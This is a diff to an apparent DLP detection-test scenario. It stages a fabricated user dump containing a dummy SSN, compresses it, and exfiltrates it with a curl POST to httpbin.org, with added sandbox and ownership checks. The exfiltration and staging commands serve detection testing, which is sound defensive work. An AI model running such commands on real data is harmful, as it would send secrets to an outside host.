@@ -34,7 +34,7 @@ correlated DLP incident within 300 seconds.
 `id: step-01` · identity `svc-backup` · [`T1074.001`](https://attack.mitre.org/techniques/T1074/001/)
 
 ```bash
-mkdir -p /tmp/cortex_dlp_cross
+rm -rf /tmp/cortex_dlp_cross && mkdir -m 700 /tmp/cortex_dlp_cross || { echo "sandbox /tmp/cortex_dlp_cross could not be created fresh: something else is at that path" >&2; exit 1; }
 cat << 'EOF' > /tmp/cortex_dlp_cross/db_users_dump.sql
 -- DUMP TABLE users
 INSERT INTO users (id, name, email, ssn, pin_hash) VALUES (1, 'Admin User', 'admin@corp.internal', '999-11-2222', 'e80b5017098950fc58aad83c8c14978e');
@@ -52,7 +52,7 @@ EOF
 `id: step-02` · identity `svc-backup` · [`T1560.001`](https://attack.mitre.org/techniques/T1560/001/) · descends from `step-01` via `process_lineage`
 
 ```bash
-gzip -c /tmp/cortex_dlp_cross/db_users_dump.sql > /tmp/cortex_dlp_cross/staged_payload.gz
+[ "$(stat -c %F:%u:%a /tmp/cortex_dlp_cross 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortex_dlp_cross is missing or not ours: step-01 did not complete" >&2; exit 1; }; gzip -c /tmp/cortex_dlp_cross/db_users_dump.sql > /tmp/cortex_dlp_cross/staged_payload.gz
 ```
 
 | Expected detection | Plane | Type | Card |
@@ -64,6 +64,7 @@ gzip -c /tmp/cortex_dlp_cross/db_users_dump.sql > /tmp/cortex_dlp_cross/staged_p
 `id: step-03` · identity `svc-backup` · [`T1048`](https://attack.mitre.org/techniques/T1048/) · descends from `step-02` via `endpoint_network_stitch`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortex_dlp_cross 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortex_dlp_cross is missing or not ours: step-01 did not complete" >&2; exit 1; }
 curl -sk -X POST --data-binary "@/tmp/cortex_dlp_cross/staged_payload.gz" \
   -H "Content-Type: application/octet-stream" \
   https://httpbin.org/post || true
